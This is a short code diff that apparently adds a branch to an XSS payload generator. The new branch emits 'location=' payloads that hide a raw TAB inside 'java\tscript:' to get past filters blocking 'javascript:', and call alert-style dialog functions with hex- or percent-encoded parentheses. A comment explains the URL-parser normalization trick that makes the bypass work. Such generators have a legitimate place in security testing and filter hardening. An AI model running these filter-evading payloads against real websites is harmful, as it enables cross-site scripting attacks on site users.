@@ -428,6 +428,29 @@ def noparens_funcs(
                     out.append(
                         f'location={q}javascript:al{q}+{q}ert%281%29{q}'
                     )
+    elif kw.get("java_raw_tab", True):
+        # `javascript:` needle blocked but a raw TAB inside the scheme
+        # survives — `location=` normalizes `java<TAB>script:` back to
+        # `javascript:` (URL parsers strip ASCII TAB/LF pre-scheme). Raw LF
+        # would terminate the JS string literal, so TAB is the only spelling.
+        pct_ok = kw.get("double_url_lt", True)
+        for q in quotes:
+            for name in DIALOG_FUNCS:
+                if kw.get(name, True):
+                    arg_hex = (
+                        "\\x28\\x29" if name == "print" else "\\x281\\x29"
+                    )
+                    out.append(
+                        f"location={q}java\tscript:{name}{arg_hex}{q}"
+                    )
+                    if pct_ok:
+                        arg_pct = (
+                            "%28%29" if name == "print" else "%281%29"
+                        )
+                        out.append(
+                            f"location={q}java\tscript:{name}{arg_pct}{q}"
+                        )
+                    break
 
     return out
 
